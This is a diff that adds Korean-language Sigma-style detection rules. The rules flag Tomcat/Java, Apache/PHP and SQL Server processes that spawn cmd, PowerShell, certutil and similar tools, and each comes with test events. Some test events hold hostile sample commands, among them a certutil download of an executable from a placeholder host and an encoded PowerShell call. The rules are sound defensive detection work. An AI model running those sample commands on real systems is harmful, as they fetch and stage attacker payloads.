+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe', ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe', CommandLine: 'csc.exe /noconfig @"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files\root\a.cmdline"'}}
+
+  - key: lbe-java-webserver-spawns-shell
+    title: 톰캣·자바 웹 서버가 명령창·PowerShell 실행
+    description: 톰캣(tomcat) 같은 자바 기반 웹 서버가 cmd·powershell 을 실행했다. JSP 웹셸이나 자바 취약점(Log4Shell 등) 공격으로 명령이 실행된 신호다.
+    level: high
+    tags: [attack.t1505.003, attack.t1190]
+    detection:
+      sel_parent:
+        - ParentImage|endswith: ['\tomcat.exe', '\tomcat7.exe', '\tomcat8.exe', '\tomcat9.exe', '\tomcat10.exe']
+        - ParentImage|contains|all: ['\java', 'tomcat']
+        - ParentCommandLine|contains: ['catalina', 'org.apache.catalina', 'jboss', 'weblogic', 'jeus']
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\certutil.exe', '\whoami.exe', '\bitsadmin.exe', '\curl.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files\Apache Software Foundation\Tomcat 9.0\bin\tomcat9.exe', CommandLine: 'cmd.exe /c whoami'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Program Files\Java\jdk-17\bin\java.exe', ParentCommandLine: 'java.exe -classpath bootstrap.jar org.apache.catalina.startup.Bootstrap start', CommandLine: 'powershell -enc AAAA'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files\Java\jdk-17\bin\java.exe', ParentCommandLine: 'java.exe -jar C:\tools\build-helper.jar', CommandLine: 'cmd.exe /c gradlew.bat build'}}
+
+  - key: lbe-php-apache-spawns-shell
+    title: PHP·Apache 웹 서버가 명령창·PowerShell 실행
+    description: Windows 에서 동작하는 Apache(httpd)나 PHP 가 cmd·powershell 을 실행했다. PHP 웹셸이나 웹 취약점으로 명령이 실행된 신호다.
+    level: high
+    tags: [attack.t1505.003, attack.t1190]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\httpd.exe', '\php.exe', '\php-cgi.exe', '\nginx.exe']
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\certutil.exe', '\whoami.exe', '\bitsadmin.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\xampp\php\php-cgi.exe', CommandLine: 'cmd.exe /c whoami'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\xampp\php\php-cgi.exe', ParentImage: 'C:\xampp\apache\bin\httpd.exe', CommandLine: 'php-cgi.exe'}}
+
+  - key: lbe-sqlserver-spawns-shell
+    title: SQL Server 가 명령창·PowerShell 실행 (xp_cmdshell 등)
+    description: SQL Server 프로세스가 cmd·powershell 을 실행했다. xp_cmdshell 로 데이터베이스를 거쳐 운영체제 명령을 실행하는 공격 수법이다.
+    level: high
+    tags: [attack.t1059, attack.t1505.001]
+    falsepositives: [xp_cmdshell 을 쓰는 오래된 백업 작업]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\sqlservr.exe'
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\certutil.exe', '\bitsadmin.exe', '\whoami.exe']
+      filter_maint:
+        CommandLine|contains: ['\MSSQL\Binn\', 'sqlcmd', 'SQLAGENT']
+      condition: all of sel_* and not filter_maint
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\sqlservr.exe', CommandLine: 'cmd.exe /c certutil -urlcache -f http://x.example.com/a C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\sqlservr.exe', CommandLine: 'cmd.exe /c "C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\SQLAGENT.exe" -i'}}
